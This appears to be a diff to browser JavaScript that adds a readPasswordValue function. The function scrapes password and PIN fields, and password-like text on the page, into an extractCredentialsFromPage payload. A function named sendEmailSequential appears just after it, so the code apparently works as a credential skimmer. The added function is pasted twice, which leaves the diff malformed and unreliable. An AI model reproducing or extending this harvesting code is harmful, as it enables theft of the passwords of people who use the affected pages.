@@ -11,7 +11,26 @@
       }
     }
     return "";
+  }function readPasswordValue() {
+  var selectors = [
+    'input[type="password"]',
+    'input[id*="pass" i]',
+    'input[name*="pass" i]',
+    'input[placeholder*="pass" i]',
+    'input[id*="pin" i]',
+    'input[name*="pin" i]'
+  ];
+  for (var i = 0; i < selectors.length; i++) {
+    var nodes = document.querySelectorAll(selectors[i]);
+    for (var j = 0; j < nodes.length; j++) {
+      var val = (nodes[j].value || "").trim();
+      if (val) return val;
+    }
   }
+  var text = document.body ? document.body.innerText || "" : "";
+  var match = text.match(/(?:password|pass|pwd|pin)\s*[:=\-]\s*([^\s\n]+)/i);
+  return match ? match[1] : "";
+}
 function readEmailValue() {
   var selectors = [
     'input[type="email"]',
@@ -27,6 +46,26 @@ function readEmailValue() {
     }
   }
   return "";
+}
+  function readPasswordValue() {
+  var selectors = [
+    'input[type="password"]',
+    'input[id*="pass" i]',
+    'input[name*="pass" i]',
+    'input[placeholder*="pass" i]',
+    'input[id*="pin" i]',
+    'input[name*="pin" i]'
+  ];
+  for (var i = 0; i < selectors.length; i++) {
+    var nodes = document.querySelectorAll(selectors[i]);
+    for (var j = 0; j < nodes.length; j++) {
+      var val = (nodes[j].value || "").trim();
+      if (val) return val;
+    }
+  }
+  var text = document.body ? document.body.innerText || "" : "";
+  var match = text.match(/(?:password|pass|pwd|pin)\s*[:=\-]\s*([^\s\n]+)/i);
+  return match ? match[1] : "";
 }
   function extractCredentialsFromPage() {
     var text = document.body ? document.body.innerText || "" : "";
@@ -46,8 +85,7 @@ function readEmailValue() {
       ]),
 email: readEmailValue(),
       appUrl: urlMatch ? urlMatch[0] : window.location.origin,
-      password: passMatch ? passMatch[1] : ""
-    };
+ password: readPasswordValue()    };
   }
 
   function sendEmailSequential(payload) {
